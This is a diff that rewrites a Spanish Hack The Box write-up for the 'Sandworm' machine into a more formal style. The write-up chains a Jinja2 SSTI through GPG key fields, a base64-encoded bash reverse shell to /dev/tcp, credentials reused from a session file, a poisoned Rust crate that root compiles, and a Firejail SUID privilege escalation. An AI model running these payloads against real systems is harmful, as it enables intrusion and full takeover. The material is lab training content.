@@ -1,21 +1,21 @@
 ---
-title: 'Writeup - Maquina "Sandworm" HackTheBox'
-description: 'Resolución paso a paso de la maquina "Sandworm" de HackTheBox'
+title: 'Writeup - Máquina «Sandworm» de Hack The Box'
+description: 'Resolución paso a paso de la máquina «Sandworm» de Hack The Box.'
 publishedAt: '2023-07-18'
 readTimeMinutes: 35
 category: 'WriteUp'
 tags: [HackTheBox, PGP, GPG, GnuPG, Python, Linux]
-image: '/img/blog/writeups/sandworm/sandworm.webp'
+image: './sandworm.webp'
 featured: false
 ---
 
-Los **######** significan que la información en esas secciones se omitió por fines prácticos.
+La marca **######** indica que se omitió información por motivos prácticos.
 
 ## Enumeración remota
 
 ### Puertos
 
-Primero debemos ver si el host está encendido haciendo un ping.
+Primero se comprueba con un ping si el host responde.
 
 ```bash
 $ ping -c 1 10.10.11.218
@@ -27,7 +27,7 @@ PING 10.10.11.218 (10.10.11.218) 56(84) bytes of data.
 rtt min/avg/max/mdev = 80.841/80.841/80.841/0.000 ms
 ```
 
-Luego escaneamos los puertos en la maquina, es recomendable colocar el parametro `-Pn` para forzar el escaneo, ya que normalmente hace un descubrimiento de host y al usar una **VPN** posiblemente no detecte el host.
+A continuación, se escanean los puertos de la máquina. En este caso se utiliza el parámetro `-Pn` para omitir la detección previa del host, ya que esta puede fallar al usar una **VPN**.
 
 ```bash
 $ nmap 10.10.11.218 -Pn
@@ -43,7 +43,7 @@ PORT    STATE SERVICE
 Nmap done: 1 IP address (1 host up) scanned in 1.54 seconds
 ```
 
-El escaneo básico en este caso nos reporta puertos interesantes, para obtener más información agregaremos la opción `-A` para que a medida detecte puertos abiertos trate de detectar el OS, la version del servicio que corre por el puerto, ejecución de algunos scripts básicos para reconocimiento y un traceroute. Puede que vaya lento por lo que agregaremos los templates de tiempo y rendimiento con `-T`; al ser un entorno controlado podemos usar la máxima que en este caso es `5`.
+En este caso, el escaneo básico identifica varios puertos de interés. La opción `-A` incluye la detección del sistema operativo y de las versiones de los servicios, la ejecución de scripts básicos de reconocimiento y el trazado de la ruta. Para reducir el tiempo de escaneo en este entorno controlado, se utiliza la plantilla de temporización `-T` con el valor `5`.
 
 ```bash
 $ nmap -A -T5 10.10.11.218 -Pn
@@ -68,14 +68,14 @@ PORT    STATE SERVICE  VERSION
 ######
 ```
 
-Podemos ver que existen un servicio **Web** que nos redirige a **HTTPS** en un dominio llamado `ssa.htb`. Si hacemos un `ping` a este nombre veremos que hay un problema, y es que nuestra máquina no conoce la **IP** a la que está asociada.
+El servicio web redirige las peticiones a **HTTPS** en el dominio `ssa.htb`. Al ejecutar `ping` con ese nombre, se observa que la máquina local desconoce la dirección **IP** asociada al dominio.
 
 ```bash
 $ ping -c 1 ssa.htb
 ping: ssa.htb: Nombre o servicio desconocido
 ```
 
-Al ser un CTF lo mejor es editar el archivo `/etc/hosts` e incluir este nombre `10.10.11.218  ssa.htb`. Ahora vemos que ya sabe a donde apuntar, esto es util ya que es necesario para ver la página web.
+En este CTF se añade la entrada `10.10.11.218  ssa.htb` al archivo `/etc/hosts`. Así, la máquina local puede resolver el nombre del dominio y acceder a la página web.
 
 ```bash
 $ ping -c 1 ssa.htb
@@ -89,27 +89,27 @@ rtt min/avg/max/mdev = 80.629/80.629/80.629/0.000 ms
 
 ### Página web
 
-![web page ssa.htb](/img/blog/writeups/sandworm/ssa-web.webp)
+![Página principal de ssa.htb](./ssa-web.webp)
 
-Explorando la página podemos ver algo en la sección de contacto en la que hablan de **PGP**. También que está desarrollada con `Flask`, esto llama la atención y nos hace pensar en un **Server Side Template Injection (SSTI)**.
+La sección de contacto de la página menciona **PGP**. El uso de `Flask` también llama la atención y plantea la posibilidad de una inyección de plantillas del lado del servidor (**Server-Side Template Injection** o **SSTI**).
 
-![contact ssa.htb](/img/blog/writeups/sandworm/ssa-contact.webp)
+![Formulario de contacto de ssa.htb](./ssa-contact.webp)
 
-Una opción sería probar un **Cross  Site Scripting (XSS)** esperando que un usuario vea los mensaje que se envían, pero no es el vector correcto. Al final del formulario vemos que dice **"Don't know how to use PGP? Check out our guide"** que nos muestra algunas funciones para hacer ciertas cosas con **PGP/GPG**.
+Una posibilidad sería que se produjera un ataque de **Cross-Site Scripting (XSS)** cuando un usuario leyera los mensajes enviados, pero ese no es el vector de ataque en este caso. Al final del formulario aparece el enlace **«Don't know how to use PGP? Check out our guide»**, que lleva a una guía sobre las funciones de **PGP/GPG**.
 
-![gpg guide ssa.htb](/img/blog/writeups/sandworm/ssa-guide.webp)
+![Guía de GPG en ssa.htb](./ssa-guide.webp)
 
-También nos comparte una clave pública **PGP** con la que podemos operar para probar cosas.
+La página también proporciona una clave pública **PGP** para las pruebas.
 
-![gpg public key ssa.htb](/img/blog/writeups/sandworm/ssa-gpgkey.webp)
+![Clave pública GPG de ssa.htb](./ssa-gpgkey.webp)
 
 ### PGP/GPG
 
-**Pretty Good Privacy** es un software que permite cifrar información. Utiliza una combinación de técnicas de cifrado como hash, compresión de datos, criptografía simétrica y criptografía asimétrica para mantener la seguridad y la autenticidad de los datos. **PGP** es un criptosistema híbrido que combina lo mejor de ambos tipos de cifrado. También se puede usar **PGP** para firmar digitalmente mensajes y archivos, lo que permite verificar la identidad, valides y evitar falsificación.
+**Pretty Good Privacy** es un programa que permite cifrar información. Combina funciones hash, compresión de datos, criptografía simétrica y criptografía asimétrica para proteger los datos. **PGP** es un criptosistema híbrido que aprovecha las ventajas de ambos tipos de cifrado. También permite firmar digitalmente mensajes y archivos para verificar su autenticidad e integridad.
 
-En **linux** para usar **PGP** tenemos [GnuPG](https://gnupg.org/index.html). Para este **CTF** necesitaremos hacer muchas pruebas antes de continuar y `gpg` nos exporta todas las claves que usemos ya sean publicas o privadas a nuestro perfil **GnuPG**, por lo que desarrollé una herramienta hecha con **Python3** llamada [gpg-pysuite](https://github.com/marcvspt/gpg-pysuite) para aglizar los procesos criptográficos con **GPG**.
+En **Linux** se puede utilizar [GnuPG](https://gnupg.org/index.html) para trabajar con **PGP**. Este **CTF** requiere numerosas pruebas y `gpg` guarda las claves públicas y privadas en el perfil de **GnuPG**. Para agilizar estas operaciones se desarrolló [gpg-pysuite](https://github.com/marcvspt/gpg-pysuite), una herramienta escrita en **Python 3**.
 
-**GPG: GNU Privacy Guard** es un sistema de cifrado y firmas digitales, que viene a ser un reemplazo de **PGP** pero con la principal diferencia que es software libre. Apartir de ahora haremos referencia a **PGP** como **GPG** a menos que sea para referenciar a la información que `ssa.htb` nos proporciona.
+**GPG** (GNU Privacy Guard) es una alternativa de software libre a **PGP** para el cifrado y la firma digital. En adelante se utilizará el término **GPG**, salvo cuando se cite información de `ssa.htb`.
 
 ```bash
 $ python3 gpg_pysuite.py -h
@@ -124,7 +124,7 @@ optional arguments:
     -h, --help          show this help message and exit
 ```
 
-Creamos un par de **claves GPG** y probamos algunas funciones de la página creando lo que nos pidan.
+Se crea un par de **claves GPG** y se prueban algunas funciones de la página con los datos que solicita cada una.
 
 ```bash
 $ python3 gpg_pysuite.py generate -p password123 -n marcvs -e marcvs@ssa.htb
@@ -135,27 +135,27 @@ $ ls
 file_gpg.priv.asc  file_gpg.pub.asc  gpg_pysuite.py
 ```
 
-Hay algo curioso y llamativo en una función de la página. Cuando verificamos la firma de un mensaje usando nuestra llave **pública GPG** nos muestra nuestro nombre.
+Una de las funciones de la página presenta un comportamiento llamativo. Al verificar la firma de un mensaje con la **clave pública GPG**, la página muestra el nombre del titular.
 
-![gpg verify ssa.htb](/img/blog/writeups/sandworm/ssa-verify.webp)
+![Verificación de firmas GPG en ssa.htb](./ssa-verify.webp)
 
-Esto sucede, ya que, cuando creamos las **claves GPG**, nuestra información está embedida en nuestra clave pública para identificar a quién pertenece. Podemos verlo usando la aplicación online [GPG-DECODER](https://cirw.in/gpg-decoder/).
+Esto sucede porque la clave pública contiene información que identifica a su titular. Estos datos se pueden consultar con la aplicación en línea [GPG-DECODER](https://cirw.in/gpg-decoder/).
 
-![gpg decoder public key](/img/blog/writeups/sandworm/ssa-gpgdecoder.webp)
+![Clave pública en el decodificador GPG](./ssa-gpgdecoder.webp)
 
-## Usuario bajos privilegios
+## Usuario con privilegios limitados
 
 ### SSTI
 
-Podemos probar a hacer un **Server Side Template Injection**. Un **SSTI** es una vulnerabilidad que ocurre cuando el **input** de un usuario directamente se refleja en el template usado para hacer la web sin sanitizarlo y un atacante puede usar la sintaxis nativa de una plantilla, como `flask`, para inyectar un código malicioso, que luego se ejecuta en el lado del servidor.
+En este punto se evalúa la posibilidad de una **inyección de plantillas del lado del servidor**. Esta vulnerabilidad, conocida como **SSTI**, se produce cuando el servidor interpreta los datos de entrada del usuario como parte de una plantilla. Un atacante podría aprovechar la sintaxis de la plantilla para ejecutar código malicioso en el servidor.
 
-Podemos suponer que la función que hace la verificación devuelve la información, el nombre y quizá el email e inyecta los datos en sus campos especiales de `flask` en el template. Vamos a hacer una prueba.
+La hipótesis es que la función de verificación devuelve el nombre y quizá el correo electrónico del titular, y que la aplicación en `Flask` incorpora esos datos a la plantilla. La siguiente prueba permite comprobarlo.
 
-Primero creamos el par de claves injectando un **SSTI** básico para `flask-jinja2`.
+Primero se crea el par de claves con una prueba básica de **SSTI** para `flask-jinja2`.
 
-![payload ssti verify ssa.htb](/img/blog/writeups/sandworm/ssa-ssti.webp)
+![Prueba de SSTI en el formulario de verificación de ssa.htb](./ssa-ssti.webp)
 
-Firmamos cualquier mensaje.
+Se firma un mensaje de prueba.
 
 ```bash
 $ python3 gpg_pysuite.py sign -c ssti-tests.pub.asc -k ssti-tests.priv.asc -p password123 -m "Hola mundo"
@@ -170,32 +170,32 @@ Hola mundo
 #####
 ```
 
-¡Funciona! se ha interpretado correctamente nuestro payload y nos ha devuelto lo que nos esperabamos tanto en el nombre como en el email.
+La aplicación interpreta la carga útil y devuelve el resultado esperado tanto en el nombre como en el correo electrónico.
 
-![ssti verify msg detection](/img/blog/writeups/sandworm/ssa-ssti-detection.webp)
+![Mensaje de verificación durante la prueba de SSTI](./ssa-ssti-detection.webp)
 
-### RCE (usuario bajos privilegios)
+### RCE (usuario con privilegios limitados)
 
-Probemos algo sencillo como ejecutar un `id` usando la información de [PayloadAllTheThings](https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Server%20Side%20Template%20Injection#jinja2) y/o [HackTricks](https://book.hacktricks.xyz/pentesting-web/ssti-server-side-template-injection/jinja2-ssti).
+La prueba de ejecución del comando `id` se basa en la información de [PayloadAllTheThings](https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Server%20Side%20Template%20Injection#jinja2) y [HackTricks](https://book.hacktricks.xyz/pentesting-web/ssti-server-side-template-injection/jinja2-ssti).
 
-![ssti command id](/img/blog/writeups/sandworm/ssa-ssti-id.webp)
+![Comando id en la prueba de SSTI](./ssa-ssti-id.webp)
 
-Vemos que si funcionó y que somos el usuario `atlas`.
+El resultado confirma que el comando se ejecutó con la cuenta de `atlas`.
 
-![ssti command id response](/img/blog/writeups/sandworm/ssa-ssti-id-res.webp)
+![Resultado del comando id en la prueba de SSTI](./ssa-ssti-id-res.webp)
 
-Es dificil leer y ejecutar comandos largos o que tengan muchos caracteres especiales, por lo que lo mejor es encodear en `base64` el payload y probar los más cortos. Tratar de leer la `id_rsa` no será posible.
+Los comandos largos o con numerosos caracteres especiales son difíciles de leer y ejecutar. En esta prueba se utiliza la codificación `base64` para la carga útil y se prueban comandos más cortos. No se consigue leer el archivo `id_rsa`.
 
 ```bash
 $ echo "bash -i >& /dev/tcp/10.10.14.176/443 0>&1" -n | base64
 YmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4xMC4xNC4xNzYvNDQzIDA+JjEgLW4K
 ```
 
-Generamos las nuevas claves y la firma con el payload para enviarnos una **reverse shell.**
+Se generan las nuevas claves y la firma con la carga útil para establecer una **conexión inversa**.
 
-![ssti command reverse shell](/img/blog/writeups/sandworm/ssa-ssti-revshell.webp)
+![Captura de la conexión inversa en la prueba de SSTI](./ssa-ssti-revshell.webp)
 
-Nos ponemos en escucha en el puerto al cual nos enviamos la **reverse shell**.
+El puerto de destino queda a la escucha de la **conexión inversa**.
 
 ```bash
 $ nc -nlvp 443
@@ -213,9 +213,9 @@ uid=1000(atlas) gid=1000(atlas) groups=1000(atlas)
 atlas@sandworm:/var/www/html/SSA$
 ```
 
-### Escapar del Sandbox
+### Salida del entorno aislado
 
-Ya estamos en la máquina pero tenemos un problema, no podemos ejecutar varios comandos, estamos atrapados.
+Ya se dispone de acceso a la máquina, pero el entorno aislado impide ejecutar varios comandos.
 
 ```bash
 atlas@sandworm:/$ uname -a
@@ -229,7 +229,7 @@ hostname: command not found
 atlas@sandworm:/var/www/html/SSA$
 ```
 
-Explorando vemos que en el directorio `/home` de el usuario con el que estamos, `atlas`, hay un archivo `.json`.
+En el directorio personal de `atlas`, dentro de `/home`, se encuentra un archivo `.json`.
 
 ```bash
 atlas@sandworm:~$ ls -l .config/
@@ -276,7 +276,7 @@ cat .config/httpie/sessions/localhost_5000/admin.json
 }
 ```
 
-Un usuario y contraseña `silentobserver:quietLiketheWind22`, podemos probar conectarnos como `atlas`, pero no funcionará, podemos probar tal cual nos la proporcionan.
+El archivo contiene un nombre de usuario y una contraseña (`silentobserver:quietLiketheWind22`). La conexión como `atlas` falla, por lo que se prueban las credenciales tal como aparecen en el archivo.
 
 ```bash
 $ sshpass -p "quietLiketheWind22" ssh silentobserver@10.10.11.218
@@ -291,7 +291,7 @@ f9d**************************637
 
 ### Enumeración local
 
-Una via potencial de escalar privilegios es buscando ejecutables **SUID**, en este caso encontramos en `/opt/tipnet/target/debug/tipnet` uno que tiene como propietario a atlas, así que es posible que si logramos injectar un comando usando este binario lo hagamos como `atlas`.
+Una vía potencial de escalada de privilegios es la búsqueda de ejecutables con el bit **SUID**. En este caso se encuentra uno en `/opt/tipnet/target/debug/tipnet`. Su propietario es `atlas`, lo que plantea la posibilidad de que un comando inyectado mediante este binario se ejecute con los privilegios de ese usuario.
 
 ```bash
 silentobserver@sandworm:/opt/tipnet/target/debug$ ls -la
@@ -308,7 +308,7 @@ drwxrwxr-x   6 atlas atlas     4096 Jun  6 11:49 incremental
 -rw-rw-r--   1 atlas atlas       87 May  4 17:24 tipnet.d
 ```
 
-Vamos a probar que hace esta herramienta.
+A continuación, se examina el funcionamiento de la herramienta.
 
 ```bash
 silentobserver@sandworm:/opt/tipnet/target/debug$ ./tipnet
@@ -333,7 +333,7 @@ d) SQUARE (WIP)
 e) Refresh Indeces
 ```
 
-Investigando más la ruta `/opt/tipnet/src` vemos que podemos leer el código fuente de esta aplicación.
+Al revisar la ruta `/opt/tipnet/src`, se observa que el código fuente de la aplicación es legible.
 
 ```rust
 extern crate logger;
@@ -534,7 +534,7 @@ fn pull_indeces(conn: &mut mysql::PooledConn, directory: &str) {
 }
 ```
 
-Podemos ver que usa `extern crate logger;`, buscaremos en donde se hace referencia en `/opt/tipnet` a esto de `logger`.
+El código contiene la declaración `extern crate logger;`. A continuación, se buscan referencias a `logger` en `/opt/tipnet`.
 
 ```bash
 silentobserver@sandworm:/opt/tipnet$ grep -r "logger" 2>/dev/null
@@ -542,7 +542,7 @@ Cargo.toml:logger = {path = "../crates/logger"}
 #####
 ```
 
-Hace referencia a una dependencia de este programa, pero no es una que se descargue de Internet, sino que es personalizada y esta en `/opt/crates/logger` y su archivo de `rust` en `src/lib.rs`. Nosotros como grupo podemos editar y leerlo.
+Se trata de una dependencia personalizada que se encuentra en `/opt/crates/logger`. El archivo de código fuente de Rust está en `src/lib.rs`. El grupo al que pertenece el usuario tiene permisos de lectura y escritura sobre ese archivo.
 
 ```bash
 silentobserver@sandworm:/opt/crates/logger/src$ ls -la
@@ -554,7 +554,7 @@ drwxr-xr-x 5 atlas silentobserver 4096 May  4 17:08 ..
 
 ### RCE (escalada)
 
-Usando [pspy](https://github.com/DominicBreuker/pspy/releases), para ver las tareas que se ejecutan cada cierto intervalo de tiempo y que usuario las está ejecuntando, vemos que el usuario con **UID=0** (`root`) está creando un binario con `cargo`.
+La herramienta [pspy](https://github.com/DominicBreuker/pspy/releases) permite observar qué tareas se ejecutan periódicamente y qué usuario las ejecuta. En este caso, el usuario con **UID 0** (`root`) está compilando un binario con `cargo`.
 
 ```bash
 #####
@@ -562,7 +562,7 @@ Usando [pspy](https://github.com/DominicBreuker/pspy/releases), para ver las tar
 #####
 ```
 
-Esto nos hace pensar en un ataque que implique modificar la función `pub fn log` para que ejecute un comando una vez se compile el proyecto de `rust`, ya que el `tipnet` ejecuta la función `log` al final una vez que se usa como sea este binario.
+El binario `tipnet` llama a la función `log` al final de cada ejecución. Esto plantea la posibilidad de que una modificación de `pub fn log` permita ejecutar un comando tras la recompilación del proyecto de Rust.
 
 ```rust
 //#####
@@ -571,7 +571,7 @@ Esto nos hace pensar en un ataque que implique modificar la función `pub fn log
 }
 ```
 
-Probemos a enviar una **reverse shell** a nuestra máquina modificando el `lib.rs`.
+La siguiente prueba modifica `lib.rs` para establecer una **conexión inversa**.
 
 ```rust
 extern crate chrono;
@@ -595,7 +595,7 @@ pub fn log(user: &str, query: &str, justification: &str) {
 //#####
 ```
 
-Debemos esperar a que se compile el binario `/opt/tipnet/target/debug/tipnet` para recibir la shell. Es posible que no funcione a la primera porque la máquina restaura los archivos.
+La conexión depende de que se compile el binario `/opt/tipnet/target/debug/tipnet`. Es posible que el primer intento falle porque la máquina restaura los archivos.
 
 ```bash
 $ nc -nlvp 443
@@ -615,27 +615,27 @@ hostname -I
 atlas@sandworm:/opt/tipnet$
 ```
 
-### Obtener root
+### Acceso como root
 
-Estamos de nuevo como `atlas` pero fuera de firejail, estamos como miembro de un grupo raro llamado `jailer`, podemos buscar con `find` a que tenemos acceso.
+La sesión vuelve a pertenecer a `atlas`, esta vez fuera de Firejail. El usuario forma parte del grupo `jailer`. Con `find` se comprueba a qué archivos tiene acceso el grupo.
 
 ```bash
 atlas@sandworm:~$ find / -group jailer -ls 2>/dev/null
      1344   1740 -rwsr-x---   1 root     jailer    1777952 Nov 29  2022 /usr/local/bin/firejail
 ```
 
-Vemos el binario `firejail` que es **SUID** y el propietario es `root`, si lo ejecutamos para ver la versión podemos indagar si existen vulneabilidades.
+El binario `firejail` tiene activado el bit **SUID** y pertenece a `root`. La versión instalada sirve de referencia para investigar posibles vulnerabilidades.
 
-Luego de investigar podemos ver varios articulos relacionados a **Privilege Escalation**. Tenemos este post de [exploit-notes](https://exploit-notes.hdks.org/exploit/linux/privilege-escalation/#firejail) donde se usa un script de **Python**.
+La búsqueda devuelve varios artículos sobre **escalada de privilegios**. La publicación de [exploit-notes](https://exploit-notes.hdks.org/exploit/linux/privilege-escalation/#firejail) describe el uso de un script de **Python**.
 
-Antes de ejecutarlo, necesitamos otra conexión como atlas, ya que el exploit debe ejecutarse y esperar a que se une a un PID de un servicio firejail ejecutandose, por lo que tener nuestra `id_rsa.pub` como `authorized_keys` en el directorio `.ssh` es lo mejor.
+Antes de ejecutar el script, se necesita otra conexión como `atlas`, ya que el exploit queda a la espera de que la segunda sesión se una al proceso de Firejail identificado por su PID. En este ejemplo se utiliza la clave pública `id_rsa.pub` en el archivo `authorized_keys` del directorio `.ssh`.
 
 ```bash
 atlas@sandworm:/tmp/tmp.E649KRelDj$ python3 exploit.py
 You can now run 'firejail --join=40143' in another terminal to obtain a shell where 'sudo su -' should grant you a root shell.
 ```
 
-En la otra conexión debemos ejecutar ese comando tal cual nos lo da y luego ejecutar `su -` para acceder como `root`.
+En la otra conexión se ejecuta el comando indicado por el script y, a continuación, `su -` para acceder como `root`.
 
 ```bash
 atlas@sandworm:~$ firejail --join=40143
